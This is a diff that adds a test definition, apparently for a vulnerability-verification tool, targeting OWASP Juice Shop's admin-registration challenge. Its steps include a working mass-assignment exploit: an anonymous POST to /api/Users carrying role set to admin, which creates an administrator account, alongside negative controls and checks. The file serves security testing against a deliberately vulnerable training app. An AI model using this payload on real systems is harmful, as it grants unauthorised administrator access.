@@ -1,0 +1,85 @@
+# Juice Shop "Admin Registration" (registerAdminChallenge): POST /api/Users accepts "role": "admin". Juice Shop
+# can't delete a user (DELETE /api/Users/{id} is refused to everyone), so vf can't clean up after itself:
+# the gates hold this (G10) however clearly the role sticks. juiceshop.sh starts a fresh Juice Shop (a fresh
+# database) for every exit gate.
+format = "vf.test/1"
+
+[test]
+id = "juiceshop.j4.admin-registration"
+kind = "test"
+title = "Anyone registers an administrator account"
+oracle_class = "state_cross_principal"
+vuln_type = "mass_assignment"
+claim = "An anonymous visitor registers with \"role\": \"admin\" through POST /api/Users and gets an administrator account"
+attacker = { kind = "anonymous", principal = "anonymous" }
+victim = "{owner}"
+asset = { resource = "role", owner = "{owner}" }
+claimed = "write:role@{owner}"
+
+[params]
+owner = { type = "principal", value = "admin" }
+api = { type = "door", value = "api" }
+
+[canaries]
+user = { owner = "{owner}", field = "user.email" }
+plain = { owner = "{owner}", field = "user.email.negative" }
+
+[[step]]
+id = "baseline"
+role = "baseline"
+as = "{owner}"
+door = "{api}"
+method = "GET"
+path = "/api/Users"
+expect = { oracle = "record_present", fields = { email = "{owner.email}", role = "admin" } }
+
+[[step]]
+id = "register-plain"
+role = "negative_attack"
+as = "anonymous"
+door = "{api}"
+method = "POST"
+path = "/api/Users"
+json = { email = "{canary:plain}@juice.test", password = "vf-pw-123456", passwordRepeat = "vf-pw-123456" }
+write = true
+require = { status = [201] }
+
+[[step]]
+id = "plain-user-is-not-admin"
+role = "negative_control"
+as = "{owner}"
+door = "{api}"
+method = "GET"
+path = "/api/Users"
+expect = { oracle = "record_present", fields = { email = "{canary:plain}@juice.test", role = "admin" } }
+
+[[step]]
+id = "register-admin"
+role = "attack"
+as = "anonymous"
+door = "{api}"
+method = "POST"
+path = "/api/Users"
+json = { email = "{canary:user}@juice.test", password = "vf-pw-123456", passwordRepeat = "vf-pw-123456", role = "admin" }
+write = true
+require = { status = [201] }
+
+[[step]]
+id = "new-user-is-admin"
+role = "crossing"
+as = "{owner}"
+door = "{api}"
+method = "GET"
+path = "/api/Users"
+expect = { oracle = "record_present", fields = { email = "{canary:user}@juice.test", role = "admin" } }
+
+[impact]
+level = "observed"
+confidentiality = "low"
+integrity = "low"
+availability = "none"
+subsequent = { confidentiality = "none", integrity = "none", availability = "none" }
+
+[replay]
+clean_sessions = 2
+attempts = 1
